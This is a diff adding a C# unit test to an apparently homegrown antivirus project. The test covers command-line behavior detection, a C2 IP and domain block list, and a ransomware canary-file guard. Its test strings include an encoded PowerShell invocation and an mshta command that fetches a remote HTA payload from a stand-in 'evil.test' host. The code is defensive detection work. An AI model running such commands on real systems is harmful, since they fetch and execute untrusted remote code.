@@ -647,4 +647,46 @@ public class FallbackAndRemediationTests
         Assert.True(Remediator.CanHandle(new TinyAV.Core.Models.Detection(TinyAV.Core.Models.DetectionKind.Persistence, TinyAV.Core.Models.Severity.Critical, "Persistence.AppInitDll", @"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows\AppInit_DLLs")));
         Assert.True(Remediator.CanHandle(new TinyAV.Core.Models.Detection(TinyAV.Core.Models.DetectionKind.Persistence, TinyAV.Core.Models.Severity.Suspicious, "Persistence.ShellExt.UnsignedUserDir", @"HKCU\Software\Classes\*\shellex\ContextMenuHandlers\BadHandler")));
     }
+
+    [Fact]
+    public void GroupC_Behavior_Canary_And_NetworkGuard()
+    {
+        var wl = new WhitelistManager();
+        var ps = TinyAV.Core.Behavior.EtwBehaviorMonitor.AnalyzeCommandLine(@"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -enc SQBFAFgA", wl);
+        Assert.NotNull(ps);
+        Assert.Equal("Behavior.EncodedPowerShell", ps!.Name);
+
+        var mshta = TinyAV.Core.Behavior.EtwBehaviorMonitor.AnalyzeCommandLine(@"C:\Windows\System32\mshta.exe", "mshta https://evil.test/payload.hta", wl);
+        Assert.NotNull(mshta);
+        Assert.Equal("Behavior.MshtaRemote", mshta!.Name);
+
+        Assert.Null(TinyAV.Core.Behavior.EtwBehaviorMonitor.AnalyzeCommandLine(@"C:\Windows\System32\notepad.exe", "notepad readme.txt", wl));
+
+        var root = Path.Combine(Path.GetTempPath(), "tav_gc_" + Guid.NewGuid().ToString("N"));
+        Directory.CreateDirectory(root);
+        try
+        {
+            File.WriteAllLines(Path.Combine(root, "c2_ips.txt"), new[] { "# comment", "198.51.100.42" });
+            File.WriteAllLines(Path.Combine(root, "c2_domains.txt"), new[] { "# comment", "0.0.0.0 badc2.example" });
+            var ng = new TinyAV.Core.Network.NetworkGuard(root);
+            Assert.True(ng.IsBlockedIp("198.51.100.42"));
+            Assert.False(ng.IsBlockedIp("8.8.8.8"));
+            Assert.True(ng.IsBlockedDomain("sub.badc2.example"));
+            Assert.False(ng.IsBlockedDomain("microsoft.com"));
+
+            string? canaryHit = null;
+            using var cg = new TinyAV.Core.Behavior.CanaryGuard(new[] { root });
+            cg.Detected += d => canaryHit = d.Name;
+            cg.Start();
+            var canaryFile = Path.Combine(root, TinyAV.Core.Behavior.CanaryGuard.CanaryNames[0]);
+            Assert.True(File.Exists(canaryFile));
+            File.SetAttributes(canaryFile, FileAttributes.Normal);
+            File.WriteAllText(canaryFile, "encrypted-by-ransomware");
+            for (int i = 0; i < 20 && canaryHit == null; i++) Thread.Sleep(50);
+            Assert.Equal("Ransomware.CanaryTampered", canaryHit);
+            cg.Stop();
+            Assert.False(File.Exists(canaryFile));
+        }
+        finally { try { Directory.Delete(root, true); } catch { } }
+    }
 }
